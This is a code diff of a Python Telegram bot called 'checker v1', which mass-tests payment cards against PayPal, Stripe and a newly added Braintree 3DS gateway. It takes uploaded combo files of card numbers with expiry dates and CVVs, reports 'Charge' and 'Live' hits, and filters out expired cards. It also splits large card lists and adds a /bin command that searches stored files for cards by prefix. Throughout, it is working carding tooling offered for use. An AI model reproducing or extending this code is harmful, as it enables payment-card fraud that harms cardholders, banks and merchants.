 async def process_paypal_file(file_path, chat_id, gateway_name="PayPal", username="Unknown"):
     global gateway_index, hit_counter
     user_id = chat_id
@@ -1158,6 +1238,7 @@ async def process_paypal_file(file_path, chat_id, gateway_name="PayPal", usernam
             bot.send_message(chat_id, premium_emoji("❌ No valid cards found."))
             return
         panel_msg = bot.send_message(chat_id, premium_emoji("🎯 Start Checking..."))
+        user_status = get_user_status(user_id)
         for card_full in valid_cards:
             if stop_users.get(user_id):
                 bot.send_message(chat_id, premium_emoji("🛑 Stopped."))
@@ -1173,7 +1254,7 @@ async def process_paypal_file(file_path, chat_id, gateway_name="PayPal", usernam
             taken = round(time.time() - start_time, 2)
             if status == "approved":
                 approved += 1
-                text = await format_response(card_full, status, response, taken, gateway_url, gateway_num, user_id, "Mass")
+                text = await format_response(card_full, status, response, taken, gateway_url, gateway_num, username, user_status, "Mass")
                 msg = bot.send_message(chat_id, text)
                 try:
                     bot.pin_chat_message(chat_id, msg.message_id, disable_notification=True)
@@ -1184,16 +1265,14 @@ async def process_paypal_file(file_path, chat_id, gateway_name="PayPal", usernam
                 await send_hit(chat_id, hit_counter, username, status_text, response, gateway_name)
             elif status == "live":
                 live += 1
-                text = await format_response(card_full, status, response, taken, gateway_url, gateway_num, user_id, "Mass")
+                text = await format_response(card_full, status, response, taken, gateway_url, gateway_num, username, user_status, "Mass")
                 bot.send_message(chat_id, text)
                 hit_counter += 1
                 await send_hit(chat_id, hit_counter, username, "💵 Insufficient Funds", response, gateway_name)
             else:
                 declined += 1
-            
             markup = types.InlineKeyboardMarkup()
             markup.add(types.InlineKeyboardButton("🛑 STOP", callback_data=f"stop_mass_{user_id}"))
-            
             panel = f"""⚡ {gateway_name}
 🔗 𝐆𝐚𝐭𝐞 #{gateway_num if gateway_num else 'N/A'}
 ⏱ 𝐓𝐢𝐦𝐞: <code>{taken}s</code>
@@ -1215,6 +1294,7 @@ async def process_paypal_file(file_path, chat_id, gateway_name="PayPal", usernam
     except Exception as e:
         bot.send_message(chat_id, premium_emoji(f"❌ Error: {e}"))
 
+# ==================== File Processing (Stripe) ====================
 async def process_stripe_file(file_path, chat_id, gateway_name="Stripe", username="Unknown"):
     global hit_counter
     if not STRIPE_KEYS:
@@ -1235,6 +1315,7 @@ async def process_stripe_file(file_path, chat_id, gateway_name="Stripe", usernam
             if match:
                 valid_cards.append(match[0])
         total_cards = len(valid_cards)
+        user_status = get_user_status(user_id)
         for card_full in valid_cards:
             if stop_users.get(user_id):
                 bot.send_message(chat_id, premium_emoji("🛑 Stopped."))
@@ -1252,7 +1333,7 @@ async def process_stripe_file(file_path, chat_id, gateway_name="Stripe", usernam
             result_upper = str(result).upper()
             if "CHARGE" in result_upper:
                 approved += 1
-                text = await format_stripe_response(card_full, result, taken, user_id, "Mass")
+                text = await format_stripe_response(card_full, result, taken, username, user_status, "Mass")
                 msg = bot.send_message(chat_id, text)
                 try:
                     bot.pin_chat_message(chat_id, msg.message_id, disable_notification=True)
@@ -1262,16 +1343,14 @@ async def process_stripe_file(file_path, chat_id, gateway_name="Stripe", usernam
                 await send_hit(chat_id, hit_counter, username, "🔥 Charge", result, gateway_name)
             elif "INSUFFICIENT" in result_upper or "LIVE" in result_upper:
                 live += 1
-                text = await format_stripe_response(card_full, result, taken, user_id, "Mass")
+                text = await format_stripe_response(card_full, result, taken, username, user_status, "Mass")
                 bot.send_message(chat_id, text)
                 hit_counter += 1
                 await send_hit(chat_id, hit_counter, username, "💵 Insufficient Funds", result, gateway_name)
             else:
                 declined += 1
-            
             markup = types.InlineKeyboardMarkup()
             markup.add(types.InlineKeyboardButton("🛑 STOP", callback_data=f"stop_mass_{user_id}"))
-            
             panel = f"""⚡ {gateway_name}
 🔑 𝐊𝐞𝐲 #{key_id}
 ⏱ 𝐓𝐢𝐦𝐞: <code>{taken}s</code>
@@ -1293,116 +1372,6 @@ async def process_stripe_file(file_path, chat_id, gateway_name="Stripe", usernam
     except Exception as e:
         bot.send_message(chat_id, premium_emoji(f"❌ Error: {e}"))
 
-# ==================== Formatters ====================
-async def format_response(card_full, status, response, taken, gateway_url, gateway_num, user_id, mode="Single"):
-    bin_number = card_full.split("|")[0][:6]
-    info, bank, country = await get_bin_info(bin_number)
-    if status == "approved":
-        status_emoji = "🔥"
-        status_text = "Charge"
-    elif status == "live":
-        status_emoji = "💵"
-        status_text = "Insufficient Funds"
-    else:
-        status_emoji = "❌"
-        status_text = "Declined"
-    if user_id in ADMINS:
-        user_status = "Admin 👑"
-    elif user_id in VIP_USERS and VIP_USERS[user_id] > time.time():
-        user_status = "Premium 💎"
-    else:
-        user_status = "Free User 🤖"
-    gateway_info = ""
-    if gateway_url and gateway_num:
-        gateway_info = f"\n🔗 𝐆𝐚𝐭𝐞 #{gateway_num}: <code>{gateway_url}</code>"
-    return premium_emoji(f"""💳 #PayPal [{mode}]
-- - - - - - - - - - - - - - - - - - - - - -
-💳 𝐂𝐚𝐫𝐝: <code>{card_full}</code>
-⚡ 𝐑𝐞𝐬𝐩𝐨𝐧𝐬𝐞: <code>{response}</code>
-{status_emoji} 𝐒𝐭𝐚𝐭𝐮𝐬: {status_text}
-⏱ 𝐓𝐢𝐦𝐞: <code>{taken}s</code>
-- - - - - - - - - - - - - - - - - - - - - -
-📌 𝐈𝐧𝐟𝐨: <code>{info}</code>
-🏦 𝐁𝐚𝐧𝐤: <code>{bank}</code>
-🌐 𝐂𝐨𝐮𝐧𝐭𝐫𝐲: <code>{country}</code>
-👤 𝐑𝐞𝐪 𝐁𝐲: <code>{user_id}</code> ({user_status}){gateway_info}
-- - - - - - - - - - - - - - - - - - - - - -
-🤖 checker v1""")
-
-async def format_stripe_response(card_full, result, taken, user_id, mode="Single"):
-    bin_number = card_full.split("|")[0][:6]
-    info, bank, country = await get_bin_info(bin_number)
-    result_upper = str(result).upper()
-    if "CHARGE" in result_upper or "SUCCEEDED" in result_upper:
-        status_emoji = "🔥"
-        status_text = "Charge $1"
-    elif "INSUFFICIENT" in result_upper:
-        status_emoji = "💵"
-        status_text = "Insufficient Funds"
-    elif "LIVE" in result_upper:
-        status_emoji = "💵"
-        status_text = "Live"
-    else:
-        status_emoji = "❌"
-        status_text = "Declined"
-    if user_id in ADMINS:
-        user_status = "Admin 👑"
-    elif user_id in VIP_USERS and VIP_USERS[user_id] > time.time():
-        user_status = "Premium 💎"
-    else:
-        user_status = "Free User 🤖"
-    return premium_emoji(f"""💳 #Stripe [{mode}]
-- - - - - - - - - - - - - - - - - - - - - -
-💳 𝐂𝐚𝐫𝐝: <code>{card_full}</code>
-⚡ 𝐑𝐞𝐬𝐩𝐨𝐧𝐬𝐞: <code>{result}</code>
-{status_emoji} 𝐒𝐭𝐚𝐭𝐮𝐬: {status_text}
-⏱ 𝐓𝐢𝐦𝐞: <code>{taken}s</code>
-- - - - - - - - - - - - - - - - - - - - - -
-📌 𝐈𝐧𝐟𝐨: <code>{info}</code>
-🏦 𝐁𝐚𝐧𝐤: <code>{bank}</code>
-🌐 𝐂𝐨𝐮𝐧𝐭𝐫𝐲: <code>{country}</code>
-👤 𝐑𝐞𝐪 𝐁𝐲: <code>{user_id}</code> ({user_status})
-- - - - - - - - - - - - - - - - - - - - - -
-🤖 checker v1""")
-
-async def format_square_response(card_full, result_dict, taken, user_id, mode="Single"):
-    bin_number = card_full.split("|")[0][:6]
-    info, bank, country = await get_bin_info(bin_number)
-    status = result_dict.get('status', 'ERROR')
-    message = result_dict.get('message', '')
-    if status == "CHARGE":
-        status_emoji = "🔥"
-        status_text = "Charge 5$"
-    elif status == "APPROVED":
-        status_emoji = "💵"
-        status_text = message or "Approved"
-    elif status == "DECLINE":
-        status_emoji = "❌"
-        status_text = "Declined"
-    else:
-        status_emoji = "⚠️"
-        status_text = "Error"
-    if user_id in ADMINS:
-        user_status = "Admin 👑"
-    elif user_id in VIP_USERS and VIP_USERS[user_id] > time.time():
-        user_status = "Premium 💎"
-    else:
-        user_status = "Free User 🤖"
-    resp_display = f"{status}: {message}" if message else status
-    return premium_emoji(f"""💳 #Square [{mode}]
-- - - - - - - - - - - - - - - - - - - - - -
-💳 𝐂𝐚𝐫𝐝: <code>{card_full}</code>
-⚡ 𝐑𝐞𝐬𝐩𝐨𝐧𝐬𝐞: <code>{resp_display[:100]}</code>
-{status_emoji} 𝐒𝐭𝐚𝐭𝐮𝐬: {status_text}
-⏱ 𝐓𝐢𝐦𝐞: <code>{taken}s</code>
-- - - - - - - - - - - - - - - - - - - - - -
-📌 𝐈𝐧𝐟𝐨: <code>{info}</code>
-🏦 𝐁𝐚𝐧𝐤: <code>{bank}</code>
-🌐 𝐂𝐨𝐮𝐧𝐭𝐫𝐲: <code>{country}</code>
-👤 𝐑𝐞𝐪 𝐁𝐲: <code>{user_id}</code> ({user_status})
-- - - - - - - - - - - - - - - - - - - - - -
-🤖 checker v1""")
-
 # ==================== Start & Buttons ====================
 @bot.message_handler(commands=['start'])
 def start(message):
@@ -1410,9 +1379,7 @@ def start(message):
     user_id = message.from_user.id
     ALL_USERS.add(user_id)
     username = message.from_user.username or "No Username"
-    
     text = premium_emoji(f"⚡ Welcome! @{username} ⚡\n- - - - - - - - - - - - - - - - - - - - - -\n🚀 Bot Status: Online")
-    
     keyboard = {
         "inline_keyboard": [
             [
@@ -1428,30 +1395,27 @@ def start(message):
             ]
         ]
     }
-    
     bot.send_message(message.chat.id, text, reply_markup=json.dumps(keyboard))
 
 @bot.callback_query_handler(func=lambda call: call.data in ["auth_panel", "tools_panel", "my_account", "back_start"])
 def callback_panels(call):
     if banned_guard(call.message): return
     bot.answer_callback_query(call.id)
-    
     back_btn = [{"text": "Back", "callback_data": "back_start", "style": "danger"}]
-    
     if call.data == "auth_panel":
-        text = premium_emoji("🔐 No auth gateways available at the moment. They will be added soon.")
+        text = premium_emoji("🔐 AUTH GATEWAYS:\n\n💳 Braintree 3DS\nSend card:\n<code>/vbv [card]</code>\n\nExample:\n<code>/vbv 4111111111111111|12|25|123</code>")
         keyboard = {"inline_keyboard": [back_btn]}
     elif call.data == "tools_panel":
-        text = premium_emoji("🔧 TOOLS:\n• /clean - Clean cards file\n• /split - Split file")
+        text = premium_emoji("🔧 TOOLS:\n\n🧹 /clean — تنظيف الملفات\n📁 /split [number] — تقسيم الملف\n🔍 /bin [prefix] — بحث عن البطاقات بالبادئة")
         keyboard = {"inline_keyboard": [back_btn]}
     elif call.data == "my_account":
         username = call.from_user.username or "No Username"
-        user_status = "Admin 👑" if call.from_user.id in ADMINS else ("VIP 💎" if call.from_user.id in VIP_USERS and VIP_USERS[call.from_user.id] > time.time() else "Free User 🤖")
+        user_status = get_user_status(call.from_user.id)
         text = premium_emoji(f"👤 MY ACCOUNT:\n🆔 ID: <code>{call.from_user.id}</code>\n👤 Username: @{username}\n💎 Status: {user_status}")
         keyboard = {"inline_keyboard": [back_btn]}
     elif call.data == "back_start":
         username = call.from_user.username or "No Username"
-        text = premium_emoji(f"⚡ Welcome! @{username} ⚡\n- - - - - - - - - - - - - - - - - - - - - -\n🚀 Bot Status: Online")
+        text = premium_emoji(f"⚡ Welcome! @{username} ⚡\n- - - - - - - - - - - - - - - -\n🚀 Bot Status: Online")
         keyboard = {
             "inline_keyboard": [
                 [
@@ -1467,7 +1431,6 @@ def callback_panels(call):
                 ]
             ]
         }
-        
     bot.edit_message_text(text, call.message.chat.id, call.message.message_id, reply_markup=json.dumps(keyboard))
 
 @bot.callback_query_handler(func=lambda call: call.data == "check_panel")
@@ -1479,30 +1442,27 @@ def check_panel(call):
         "inline_keyboard": [
             [{"text": "PayPal", "callback_data": "check_paypal", "style": "primary", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["PAYPAL"]}],
             [{"text": "Stripe", "callback_data": "check_stripe", "style": "primary", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["STRIPE"]}],
-            [{"text": "Square 5$", "callback_data": "check_square", "style": "success", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["SQUARE"]}],
             [{"text": "Back", "callback_data": "back_start", "style": "danger"}]
         ]
     }
     bot.edit_message_text(text, call.message.chat.id, call.message.message_id, reply_markup=json.dumps(keyboard))
 
-@bot.callback_query_handler(func=lambda call: call.data in ["check_paypal", "check_stripe", "check_square"])
+@bot.callback_query_handler(func=lambda call: call.data in ["check_paypal", "check_stripe"])
 def check_commands_info(call):
     if banned_guard(call.message): return
     bot.answer_callback_query(call.id)
     gateway = call.data.split("_")[1]
     if gateway == "paypal":
         text = premium_emoji("💳 Send card:\n<code>/pp [card]</code>")
-    elif gateway == "stripe":
-        text = premium_emoji("💳 Send card:\n<code>/st [card]</code>")
     else:
-        text = premium_emoji("💳 Send card:\n<code>/sq [card]</code>\n\n⚠️ Square charges 5$ per card.")
+        text = premium_emoji("💳 Send card:\n<code>/st [card]</code>")
     bot.edit_message_text(text, call.message.chat.id, call.message.message_id)
 
 @bot.callback_query_handler(func=lambda call: call.data == "vip_cmds")
 def vip_cmds(call):
     if banned_guard(call.message): return
     bot.answer_callback_query(call.id)
-    text = premium_emoji("💎 PLANS & COMMANDS:\n\n🤖 FREE:\n• /start\n• /cmds\n• /pp [card]\n• /sq [card]\n• /stop\n• /code [key]\n\n💎 VIP:\n• Upload combo file (Max 2000)\n• /st [card]\n• /pp [card]\n• /sq [card]\n\n👑 ADMIN:\n• /add [url]\n• /rmadd [num]\n• /show_gateways\n• /ban_user [id]\n• /unban_user [id]\n• /banned_list\n• /prm [id] [days]\n• /rmprm [id]\n• /addkey [pk] [sk]\n• /rmkey [id]\n• /wafa [days] [max]\n• /SENT [msg]")
+    text = premium_emoji("💎 PLANS:\n\n🚧 البوت قيد التطوير\nلم يتم فتح أسعار الاشتراك بعد\n\n🤖 FREE COMMANDS:\n• /start\n• /cmds\n• /pp [card]\n• /st [card]\n• /vbv [card]\n• /bin [prefix]\n• /clean\n• /split [num]\n• /stop\n• /code [key]")
     keyboard = {"inline_keyboard": [[{"text": "Back", "callback_data": "back_start", "style": "danger"}]]}
     bot.edit_message_text(text, call.message.chat.id, call.message.message_id, reply_markup=json.dumps(keyboard))
 
@@ -1540,18 +1500,19 @@ def pp(message):
         gateway_index += 1
     msg = bot.reply_to(message, premium_emoji("💳 Checking..."))
     start_time = time.time()
-    status, response = run_async(check_card_api(card_full, gateway_url))
+    status, response = asyncio.run(check_card_api(card_full, gateway_url))
     taken = round(time.time() - start_time, 2)
-    text = run_async(format_response(card_full, status, response, taken, gateway_url, gateway_num, user_id, "Single"))
+    username = message.from_user.username or message.from_user.first_name or "Unknown"
+    user_status = get_user_status(user_id)
+    text = asyncio.run(format_response(card_full, status, response, taken, gateway_url, gateway_num, username, user_status, "Single"))
     bot.edit_message_text(text, message.chat.id, msg.message_id)
     if status == "approved" or status == "live":
         hit_counter += 1
-        username = message.from_user.username or message.from_user.first_name or "Unknown"
         if status == "approved":
             status_text = "🔥 Charge" if "CHARGE" in str(response).upper() else "🔥 Approved"
         else:
             status_text = "💵 Insufficient Funds"
-        run_async(send_hit(message.chat.id, hit_counter, username, status_text, response, gateway_name))
+        asyncio.run(send_hit(message.chat.id, hit_counter, username, status_text, response, gateway_name))
 
 @bot.message_handler(commands=['st'])
 def st_check(message):
@@ -1577,22 +1538,21 @@ def st_check(message):
     start_time = time.time()
     result = check_stripe_sync(card)
     taken = round(time.time() - start_time, 2)
-    text = run_async(format_stripe_response(card, result, taken, user_id, "Single"))
+    username = message.from_user.username or message.from_user.first_name or "Unknown"
+    user_status = get_user_status(user_id)
+    text = asyncio.run(format_stripe_response(card, result, taken, username, user_status, "Single"))
     bot.edit_message_text(text, message.chat.id, msg.message_id)
     result_upper = str(result).upper()
     if "CHARGE" in result_upper or "SUCCEEDED" in result_upper:
         hit_counter += 1
-        username = message.from_user.username or message.from_user.first_name or "Unknown"
-        run_async(send_hit(message.chat.id, hit_counter, username, "🔥 Charge", result, "Stripe"))
+        asyncio.run(send_hit(message.chat.id, hit_counter, username, "🔥 Charge", result, "Stripe"))
     elif "INSUFFICIENT" in result_upper or "LIVE" in result_upper:
         hit_counter += 1
-        username = message.from_user.username or message.from_user.first_name or "Unknown"
-        run_async(send_hit(message.chat.id, hit_counter, username, "💵 Insufficient Funds", result, "Stripe"))
+        asyncio.run(send_hit(message.chat.id, hit_counter, username, "💵 Insufficient Funds", result, "Stripe"))
 
-@bot.message_handler(commands=['sq'])
-def sq_check(message):
+@bot.message_handler(commands=['vbv'])
+def vbv_check(message):
     if banned_guard(message): return
-    global hit_counter
     user_id = message.from_user.id
     ALL_USERS.add(user_id)
     if user_id not in ADMINS and (user_id not in VIP_USERS or VIP_USERS[user_id] < time.time()):
@@ -1601,29 +1561,19 @@ def sq_check(message):
             bot.reply_to(message, premium_emoji(f"⏳ Wait {ANTI_SPAM_SECONDS}s."))
             return
         last_check_time[user_id] = now
-    if not HAS_PLAYWRIGHT:
-        bot.reply_to(message, premium_emoji("❌ Playwright not installed on server."))
-        return
     args = message.text.split()[1:]
     if not args:
-        bot.reply_to(message, premium_emoji("💡 Usage: <code>/sq [card]</code>"))
+        bot.reply_to(message, premium_emoji("💡 Usage: <code>/vbv [card]</code>"))
         return
-    card = args[0]
-    msg = bot.reply_to(message, premium_emoji("💳 Square 5$ checking..."))
+    card = " ".join(args)
+    msg = bot.reply_to(message, premium_emoji("💳 Checking Braintree 3DS..."))
     start_time = time.time()
-    result_dict = check_square_sync(card)
+    result_dict = bt_checker.check_card(card)
     taken = round(time.time() - start_time, 2)
-    text = run_async(format_square_response(card, result_dict, taken, user_id, "Single"))
-    bot.edit_message_text(text, message.chat.id, msg.message_id)
-    status = result_dict.get('status', 'ERROR')
-    message_text = result_dict.get('message', '')
     username = message.from_user.username or message.from_user.first_name or "Unknown"
-    if status == "CHARGE":
-        hit_counter += 1
-        run_async(send_hit(message.chat.id, hit_counter, username, "🔥 Charge 5$", message_text, "Square 5$"))
-    elif status == "APPROVED":
-        hit_counter += 1
-        run_async(send_hit(message.chat.id, hit_counter, username, "💵 " + (message_text or "Approved"), message_text, "Square 5$"))
+    user_status = get_user_status(user_id)
+    text = asyncio.run(format_braintree_response(card, result_dict, taken, username, user_status, "Single"))
+    bot.edit_message_text(text, message.chat.id, msg.message_id)
 
 @bot.message_handler(commands=['stop'])
 def stop(message):
@@ -1655,24 +1605,20 @@ def handle_file_panel(message):
         file_path = f"downloads/{message.document.file_id}.txt"
         with open(file_path, 'wb') as new_file:
             new_file.write(downloaded_file)
-        
         with open(file_path, 'r', encoding='utf-8', errors='ignore') as f:
             lines = f.readlines()
         card_count = sum(1 for line in lines if re.findall(r'\d{12,16}\|\d{2}\|\d{2,4}\|\d{3,4}', line))
-        
         if user_id not in ADMINS and user_id in VIP_USERS and VIP_USERS[user_id] > time.time():
             if card_count > VIP_FILE_LIMIT:
                 bot.reply_to(message, premium_emoji(f"❌ Max {VIP_FILE_LIMIT} cards for VIP!\n📊 Your file: {card_count} cards"))
                 os.remove(file_path)
                 return
-                
         pending_files[user_id] = {"file_path": file_path, "chat_id": chat_id}
-        
         keyboard = {
             "inline_keyboard": [
                 [{"text": "PayPal Check", "callback_data": "gateway_paypal", "style": "primary", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["PAYPAL"]}],
                 [{"text": "Stripe Check", "callback_data": "gateway_stripe", "style": "primary", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["STRIPE"]}],
-                [{"text": "Square 5$", "callback_data": "gateway_square", "style": "success", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["SQUARE"]}]
+                [{"text": "Braintree 3DS", "callback_data": "gateway_braintree", "style": "success", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["BOT"]}]
             ]
         }
         bot.reply_to(message, premium_emoji(f"📁 File Received!\n💳 Cards: {card_count}\n\nChoose gateway:"), reply_markup=json.dumps(keyboard))
@@ -1694,18 +1640,15 @@ def gateway_callback(call):
     username = call.from_user.username or call.from_user.first_name or "Unknown"
     file_path = pending_files[user_id]["file_path"]
     chat_id = pending_files[user_id]["chat_id"]
-    
     bot.edit_message_text(premium_emoji(f"✅ {gateway_type.upper()} selected! Processing..."), call.message.chat.id, call.message.message_id)
-    
-    gateway_name_map = {"paypal": "PayPal", "stripe": "Stripe", "square": "Square 5$"}
+    gateway_name_map = {"paypal": "PayPal", "stripe": "Stripe", "braintree": "Braintree 3DS"}
     gateway_name = gateway_name_map.get(gateway_type, "Unknown")
-    
     if gateway_type == "paypal":
-        run_async(process_paypal_file(file_path, chat_id, gateway_name, username))
+        asyncio.run(process_paypal_file(file_path, chat_id, gateway_name, username))
     elif gateway_type == "stripe":
-        run_async(process_stripe_file(file_path, chat_id, gateway_name, username))
-    elif gateway_type == "square":
-        run_async(process_square_file(file_path, chat_id, gateway_name, username))
+        asyncio.run(process_stripe_file(file_path, chat_id, gateway_name, username))
+    elif gateway_type == "braintree":
+        asyncio.run(process_braintree_file(file_path, chat_id, gateway_name, username))
     del pending_files[user_id]
 
 @bot.message_handler(commands=['clean'])
@@ -1722,16 +1665,13 @@ def clean_command(message):
         file_path = f"downloads/clean_{message.from_user.id}_{int(time.time())}.txt"
         with open(file_path, 'wb') as new_file:
             new_file.write(downloaded_file)
-        
         with open(file_path, 'r', encoding='utf-8', errors='ignore') as f:
             lines = f.readlines()
-            
         total_lines = len(lines)
         valid_cards = []
         removed = 0
         current_year = datetime.now().year
         current_month = datetime.now().month
-        
         for line in lines:
             match = re.findall(r'\d{12,16}\|\d{2}\|\d{2,4}\|\d{3,4}', line)
             if not match:
@@ -1753,15 +1693,12 @@ def clean_command(message):
             except:
                 removed += 1
                 continue
-                
         clean_file_path = f"downloads/clean_result_{message.from_user.id}_{int(time.time())}.txt"
         with open(clean_file_path, 'w', encoding='utf-8') as f:
             for card in valid_cards:
                 f.write(card + "\n")
-                
         private_count = len(valid_cards)
         private_percentage = (private_count / total_lines * 100) if total_lines > 0 else 0
-        
         result_text = f"""🧹 𝐂𝐥𝐞𝐚𝐧 𝐂𝐨𝐦𝐩𝐥𝐞𝐭𝐞!
 - - - - - - - - - - - - - - - -
 📊 𝐓𝐨𝐭𝐚𝐥 𝐜𝐚𝐫𝐝𝐬: <code>{total_lines}</code>
@@ -1774,11 +1711,9 @@ def clean_command(message):
 - - - - - - - - - - - - - - - -
 🤖 checker v1"""
         bot.edit_message_text(premium_emoji(result_text), message.chat.id, msg.message_id)
-        
         if private_count > 0:
             with open(clean_file_path, 'rb') as f:
                 bot.send_document(message.chat.id, f, caption=premium_emoji(f"✅ Cleaned Cards ({private_count})"))
-                
         os.remove(file_path)
         os.remove(clean_file_path)
     except Exception as e:
@@ -1802,7 +1737,6 @@ def split_command(message):
     except:
         bot.reply_to(message, premium_emoji("❌ Invalid number"))
         return
-        
     msg = bot.reply_to(message, premium_emoji("📁 Splitting file..."))
     try:
         os.makedirs("downloads", exist_ok=True)
@@ -1811,28 +1745,23 @@ def split_command(message):
         file_path = f"downloads/split_{message.from_user.id}_{int(time.time())}.txt"
         with open(file_path, 'wb') as new_file:
             new_file.write(downloaded_file)
-            
         with open(file_path, 'r', encoding='utf-8', errors='ignore') as f:
             lines = f.readlines()
-            
         valid_cards = []
         for line in lines:
             match = re.findall(r'\d{12,16}\|\d{2}\|\d{2,4}\|\d{3,4}', line)
             if match:
                 valid_cards.append(match[0])
-                
         total_cards = len(valid_cards)
         if total_cards < 1000:
             bot.edit_message_text(premium_emoji(f"❌ Minimum file for split is 1000 cards!\n📊 Your file: {total_cards} cards"), message.chat.id, msg.message_id)
             os.remove(file_path)
             return
-            
         cards_per_part = total_cards // num_parts
         if cards_per_part < 1:
             bot.edit_message_text(premium_emoji("❌ Too many parts for this file"), message.chat.id, msg.message_id)
             os.remove(file_path)
             return
-            
         username = message.from_user.username or message.from_user.first_name or "Unknown"
         result_text = f"""📁 𝐏𝐚𝐫𝐭𝐬 𝐂𝐨𝐦𝐩𝐥𝐞𝐭𝐞!
 - - - - - - - - - - - - - - - -
@@ -1844,7 +1773,6 @@ def split_command(message):
 - - - - - - - - - - - - - - - -
 🤖 checker v1"""
         bot.edit_message_text(premium_emoji(result_text), message.chat.id, msg.message_id)
-        
         for i in range(num_parts):
             start_idx = i * cards_per_part
             end_idx = start_idx + cards_per_part if i < num_parts - 1 else total_cards
@@ -1860,6 +1788,59 @@ def split_command(message):
     except Exception as e:
         bot.edit_message_text(premium_emoji(f"❌ Error: {e}"), message.chat.id, msg.message_id)
 
+@bot.message_handler(commands=['bin'])
+def bin_search(message):
+    if banned_guard(message): return
+    args = message.text.split()[1:]
+    if not args:
+        bot.reply_to(message, premium_emoji("💡 Usage: <code>/bin 453826</code> or <code>/bin 52041658</code>"))
+        return
+    prefix = args[0].strip()
+    if len(prefix) < 6:
+        bot.reply_to(message, premium_emoji("❌ Prefix must be at least 6 digits"))
+        return
+    msg = bot.reply_to(message, premium_emoji(f"🔍 Searching for cards starting with <code>{prefix}</code>..."))
+    try:
+        found_cards = []
+        search_dirs = ["downloads", "."]
+        for search_dir in search_dirs:
+            if not os.path.exists(search_dir):
+                continue
+            for filename in os.listdir(search_dir):
+                if not filename.endswith('.txt'):
+                    continue
+                filepath = os.path.join(search_dir, filename)
+                try:
+                    with open(filepath, 'r', encoding='utf-8', errors='ignore') as f:
+                        for line in f:
+                            match = re.findall(r'\d{12,16}\|\d{2}\|\d{2,4}\|\d{3,4}', line)
+                            if match:
+                                card = match[0]
+                                if card.startswith(prefix):
+                                    found_cards.append(card)
+                except:
+                    continue
+        found_cards = list(set(found_cards))
+        if not found_cards:
+            bot.edit_message_text(premium_emoji(f"❌ No cards found starting with <code>{prefix}</code>"), message.chat.id, msg.message_id)
+            return
+        result_file = f"downloads/bin_{prefix}_{message.from_user.id}_{int(time.time())}.txt"
+        with open(result_file, 'w', encoding='utf-8') as f:
+            for card in found_cards:
+                f.write(card + "\n")
+        result_text = f"""🔍 𝐁𝐈𝐍 𝐒𝐞𝐚𝐫𝐜𝐡 𝐑𝐞𝐬𝐮𝐥𝐭𝐬
+- - - - - - - - - - - - - - - -
+🔢 𝐏𝐫𝐞𝐟𝐢𝐱: <code>{prefix}</code>
+📊 𝐅𝐨𝐮𝐧𝐝: <code>{len(found_cards)}</code> cards
+- - - - - - - - - - - - - - - -
+🤖 checker v1"""
+        bot.edit_message_text(premium_emoji(result_text), message.chat.id, msg.message_id)
+        with open(result_file, 'rb') as f:
+            bot.send_document(message.chat.id, f, caption=premium_emoji(f"📁 Cards starting with {prefix} ({len(found_cards)})"))
+        os.remove(result_file)
+    except Exception as e:
+        bot.edit_message_text(premium_emoji(f"❌ Error: {e}"), message.chat.id, msg.message_id)
+
 # ==================== Admin Commands ====================
 @bot.message_handler(commands=['ban_user'])
 def ban_user(message):
@@ -1872,7 +1853,7 @@ def ban_user(message):
         if target == message.from_user.id: return
         add_ban(target)
         bot.reply_to(message, premium_emoji(f"✅ User <code>{target}</code> banned."))
-        try: bot.send_message(target, premium_emoji("You can no longer use the bot to lift the ban. Please contact the admin."))
+        try: bot.send_message(target, premium_emoji("⛔ You can no longer use the bot. Please contact the admin."))
         except: pass
     except: pass
 
@@ -2001,6 +1982,5 @@ if __name__ == "__main__":
             STRIPE_KEYS = json.load(f)
     except:
         STRIPE_KEYS = {}
-        
     print("🚀 Bot Started!")
     bot.infinity_polling()
